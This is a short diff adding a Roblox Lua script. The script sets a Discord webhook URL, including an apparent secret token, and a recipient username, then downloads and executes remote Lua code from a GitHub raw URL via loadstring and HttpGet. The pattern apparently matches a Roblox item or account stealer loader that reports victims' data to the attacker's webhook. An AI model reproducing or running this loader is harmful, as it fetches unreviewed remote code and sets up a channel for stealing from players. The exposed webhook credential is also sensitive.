@@ -1,0 +1,3 @@
+getgenv().Webhook = "https://discord.com/api/webhooks/1397071951104573460/chvCURksXqtCz2203Obb8bu5_EpwDXFO9GM8n_grNJOSnduaUKIhhU0X7HLRt8R18hvs"
+getgenv().Username = "ZakaaAlt"
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/Main/refs/heads/main/main.lua"))()
